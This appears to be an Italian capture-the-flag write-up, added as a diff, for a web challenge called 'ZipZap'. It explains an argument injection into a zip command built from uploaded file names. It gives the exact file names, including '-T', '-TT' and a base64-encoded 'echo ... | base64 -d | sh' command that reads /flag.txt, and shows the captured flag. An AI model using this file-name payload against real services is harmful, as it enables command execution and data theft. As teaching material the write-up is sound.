@@ -1,0 +1,57 @@
+Su ZipZap posso uploadare i file zippati che per essere salvati vengono prima unzippati per salvare i singoli file all'interno.
+
+Successivamente, io utente posso decidere di scaricare tutti i singoli file estratti dagli zip uploadati e salvati sulla piattaforma dentro un unico zip. Per fare ciò viene forgiato un comando che verrà successivamente eseguito
+
+        # Sort the file list.
+        files = sorted(files)
+
+        # Sanitize all filenames.
+        files = map(lambda x: os.path.basename(x), files)       # Serve per ottenere il nome del file base. Per sanitizzare file che si chiamano "../../file" per esempio
+
+        # check that we aren't zipping directories
+        files = filter(lambda x: not os.path.isdir(get_fullpath(x)), files)
+
+        # Limit the len of the files we are zipping. Yeah, there can't be
+        # be any files greater that app.config['MAX_UNCOMPRESSED_SIZE'], but you never know
+        files = filter(lambda x: os.stat(get_fullpath(x)).st_size <
+                       app.config['MAX_UNCOMPRESSED_SIZE'], files)
+
+    command = ['zip', new_zip_path]
+    command += files
+
+Otteniamo quindi "zip new_zip_path file1 file2 file3....", in verità è una lista, quindi command = ['zip', new_zip_path, file1, file2, file3, ...]
+
+Importante notare che "files" è una lista ordinta di file (ordinata precedentemente). A questo punto possiamo fare una injection di "argomenti" (argument injection). 
+Per esempio, chiamassi uno dei miei file "-h", allora verrebbe eseguito "zip new_zip_path -h" invocando la pagina di aiuto di zip, in questo punto (sink) sto effettivamente manipolando il flow del programma.
+
+Allora il gioco è quasi fatto, cerco sul manuale di "zip" e vedo che con l'argomento "-T" posso testare se il file è integro, mente con "-T -TT" posso fare lo stesso lavoro ma specificando un comando arbitrario per effettuare il test.
+
+Quindi ora mi basta rinominare i file in modo che il loro ordine alfabetico mi dia "zip zip_path -T -TT comando file" (mi serve almeno un file da zippare sennò non funziona). Ho scoperto che non posso fare pingback perchè webhook è bloccato da un firwall interno (non ho provato ngrok), quindi decido di cercare di eseguire "cat /flag.txt > flag_out.txt" in modo da salvare insieme agli altri file che ho mandato pure la flag stessa flag che cercavo.
+Il problema è che non posso chiamare un file con "/" perchè serve per identificare le cartelle, quindi codifico in base64 il comando, ottenendo:
+
+cat /flag.txt > flag_out.txt --> Y2F0IC9mbGFnLnR4dCA+IGZsYWdfb3V0LnR4dA==
+
+E quindi il comando di "testing" diventa
+"echo Y2F0IC9mbGFnLnR4dCA+IGZsYWdfb3V0LnR4dA== | base64 -d | sh #"
+
+Per decodificare il comando da base64, mandarlo in pasto a sh per eseguirlo e poi bloccare altri comandi eventuali eseguiti a monte.
+
+Ora per ottenere la flag mi basta fare una cartella zippata con i file chiamati "-T", "-TT", "echo Y2F0IC9mbGFnLnR4dCA+IGZsYWdfb3V0LnR4dA== | base64 -d | sh #" e "zzzz" (l'ultimo per essere sicuro che alla FINE ci sia un file da zippare), in modo che quando richiederò un download all allora viene eseguito il mio script "nascosto" e mi venga creato il nuovo file che a questo punto posso vedere (o rifare Download all per scaricarlo pure):
+
+    Congratz! Here's your flag. 
+    CCIT{z1p-T0tally_is_4n_hyper_l1nk_fl4g_proce770r}
+
+    To get the second flag, execute  /getflag
+
+
+===============================
+ATTENZIONE:
+Il comando viene eseguito come:
+
+        subprocess.run(command, stdout=devnull, stderr=devnull,
+                       shell=False, cwd=path, timeout=5)
+
+Essendo il parametro "shell=False" allora non posso provare a fare command injection all'interno dei parametri perchè gli argomenti vengono passati direttamente all'eseguibile senza passare da "/bin/bash" (o "sh")
+
+
+
